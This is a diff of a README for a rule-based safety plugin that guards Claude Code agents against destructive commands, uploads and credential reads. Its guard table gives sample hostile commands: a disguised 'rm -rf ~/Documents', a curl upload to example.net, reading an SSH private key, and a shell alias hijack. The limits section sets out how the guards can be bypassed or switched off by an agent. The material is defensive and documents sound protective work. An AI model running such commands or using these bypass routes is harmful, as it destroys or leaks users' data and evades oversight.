@@ -35,7 +35,7 @@ Updates, settings and the stricter macOS install: [docs/install.md](docs/install
 | `command-guard` | Recursive, forced or batch deletes outside the project; wiping disks or backups; download-and-run | `X=rm; $X -rf ~/Documents` |
 | `git-guard` | Git commands that destroy work | `git reset --hard` |
 | `egress-guard` | Uploads to hosts you haven't allowed | `curl -d @notes.txt https://example.net/in` |
-| `credential-guard` | Shell commands that read private keys and cloud logins | `cat ~/.ssh/id_ed25519` |
+| `credential-guard` | Reading private keys and cloud logins, or showing the values in a `.env` file, in the shell or with Claude's Read and Grep tools | `cat ~/.ssh/id_ed25519` |
 | `config-guard` | Changes to Claude's settings, hooks and `CLAUDE.md`, or your shell start-up files | `echo 'alias ls=true' >> ~/.zshrc` |
 | `listen-bind-guard` | Dev servers and tunnels open to the network | `npm run dev -- --host 0.0.0.0` |
 | `icloud-walk-guard` | macOS with iCloud only: searches that make iCloud download files again | `du -sh ~` |
@@ -50,7 +50,7 @@ This is not a sandbox: an agent that can write and run code can, in principle, d
 - **Cloud, database and deploy commands** (`aws`, `kubectl`, `terraform`, `psql`) are not judged.
 - **Scripts are not read.** A guard sees `python3 fix.py`, not what is inside the file.
 - **Some file damage gets through.** Overwriting a file is allowed, and so is deleting one named file outside the protected folders (`~/Documents`, `~/Desktop`, `~/.ssh` and others).
-- **Some secrets can still be read:** `.env` files, printed tokens (`gh auth token`), and anything opened with Claude's Read tool.
+- **Some secrets can still be read:** printed tokens (`gh auth token`), a `.env` value loaded first and printed after, and any file a program opens for itself.
 - **Publishing** with `git push` (except a force-push) or `npm publish` is not judged.
 - **Claude can override many blocks itself** by adding [a prefix](docs/install.md#settings) with a reason, which is logged. It can't for protected folders, disks, backups or its own rules. `CLAUDE_SAFETY_UNATTENDED=1` refuses every override.
 - **A determined agent can still switch the plugin off,** despite `config-guard`. The macOS [managed install](managed/) prevents it.
@@ -71,11 +71,11 @@ We sent in the laya-guard result; its maintainer merged it, then re-ran it on th
 
 Of the 132 misses in the third row, we count 124 as damage we don't claim to cover and 8 as known limits ([all listed](docs/scoreboard.md)).
 
-**Our own test, so trust it less.** Our attack program disguises dangerous commands in new ways, and first proves in a container that each does damage. Over six scored nights in December 2026, version 0.6.1 stopped 880 of 912 and blocked 0 of 237 harmless look-alikes. The latest of the six was the worst: 17 of 207 got past. [Method and every scored night](docs/evidence.md). Passing our own 2,448 test cases proves little.
+**Our own test, so trust it less.** Our attack program disguises dangerous commands in new ways, and first proves in a container that each does damage. Over six scored nights in December 2026, version 0.6.1 stopped 880 of 912 and blocked 0 of 237 harmless look-alikes. The latest of the six was the worst: 17 of 207 got past. [Method and every scored night](docs/evidence.md). Passing our own 2,697 test cases proves little.
 
 ## How it works
 
-1. Claude Code hands each shell command, file edit and web fetch to the guards before it runs.
+1. Claude Code hands each shell command, file read, file edit and web fetch to the guards before it runs.
 2. The guards work out what a command would do, looking through variables, quotes, wrappers and `sh -c`.
 3. A block tells Claude why, and what to do instead. Otherwise Claude Code's own permission rules apply.
 4. Each guard is a script with fixed rules. No AI model is called.
